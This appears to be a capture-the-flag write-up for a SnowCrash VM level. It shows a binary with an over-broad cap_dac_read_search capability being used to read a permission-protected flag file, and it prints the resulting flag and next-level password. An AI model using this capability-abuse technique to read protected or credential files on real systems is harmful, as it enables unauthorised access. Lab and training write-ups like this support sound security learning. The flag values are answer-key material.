@@ -1,0 +1,76 @@
+bonus02 — session transcript (real terminal output from the SnowCrash VM)
+=========================================================================
+
+$ ssh -p 4242 bonus02@127.0.0.1
+bonus02@snowcrash:~$ cat README
+The Mafia keeps its books in order. Always.
+
+bonus02@snowcrash:~$ id
+uid=3002(bonus02) gid=3002(bonus02) groups=3002(bonus02),1001(levelgroup),4009(bonus02_grp)
+
+----------------------------------------------------------------------
+Recon: the target and what it is
+----------------------------------------------------------------------
+
+bonus02@snowcrash:~$ ls -la /opt/snowcrash/bonus02/
+-rwxr-x--- 1 flagbonus02 bonus02_grp 16328 Jun  9  2026 mafia
+
+bonus02@snowcrash:~$ stat -c '%a %A %U:%G' /opt/snowcrash/bonus02/mafia
+750 -rwxr-x--- flagbonus02:bonus02_grp          # NOT setuid
+
+bonus02@snowcrash:~$ /opt/snowcrash/bonus02/mafia
+usage: /opt/snowcrash/bonus02/mafia <document-path>
+
+# No daemon / service / cron / timer / sudo rule runs mafia as flagbonus02:
+bonus02@snowcrash:~$ ps -u flagbonus02 -o pid,user,cmd
+    PID USER     CMD
+bonus02@snowcrash:~$ systemctl cat mafia.service
+No files found for mafia.service.
+bonus02@snowcrash:~$ grep -rsiE 'mafia|/opt/snowcrash/bonus02' /etc/systemd /lib/systemd /etc/cron* /var/spool/cron
+(nothing)
+
+----------------------------------------------------------------------
+Binary is a plain cat (carved from the VDI, disassembled host-side)
+----------------------------------------------------------------------
+
+host$ objdump -T mafia | awk '/UND/{print $NF}' | sort -u
+close  open  read  strerror  write  __errno_location  __fprintf_chk
+
+# main: argc!=2 -> usage; fd=open(argv[1],O_RDONLY);
+#       while((n=read(fd,buf,4096))>0) write(1,buf,n); close(fd);
+# No setuid, no exec, no O_NOFOLLOW, no path parsing.
+
+----------------------------------------------------------------------
+The catch: an over-broad file capability
+----------------------------------------------------------------------
+
+bonus02@snowcrash:~$ getcap /opt/snowcrash/bonus02/mafia
+/opt/snowcrash/bonus02/mafia cap_dac_read_search=ep
+
+# cap_dac_read_search = skip DAC read + directory-search checks (capabilities(7)),
+# effective+permitted from exec, even though euid stays 3002(bonus02).
+
+----------------------------------------------------------------------
+Exploit + proof
+----------------------------------------------------------------------
+
+bonus02@snowcrash:~$ ls -ld /home/flagbonus02
+drwxr-x--- 2 flagbonus02 flagbonus02 4096 Jun  9  2026 /home/flagbonus02
+
+bonus02@snowcrash:~$ cat /home/flagbonus02/.flag
+cat: /home/flagbonus02/.flag: Permission denied
+
+bonus02@snowcrash:~$ /opt/snowcrash/bonus02/mafia /home/flagbonus02/.flag
+cfiioecfib9aobid1abfa0ci8
+
+----------------------------------------------------------------------
+Verify: the flag is the bonus03 password
+----------------------------------------------------------------------
+
+$ ssh -p 4242 bonus03@127.0.0.1          # password: cfiioecfib9aobid1abfa0ci8
+bonus03@snowcrash:~$ id
+uid=3003(bonus03) gid=3003(bonus03) groups=3003(bonus03),1001(levelgroup),4010(cic_grp)
+bonus03@snowcrash:~$ cat README
+CIC watches everything. Even the things you think you hid.
+
+bonus02 SOLVED. Flag (bonus03 password): cfiioecfib9aobid1abfa0ci8
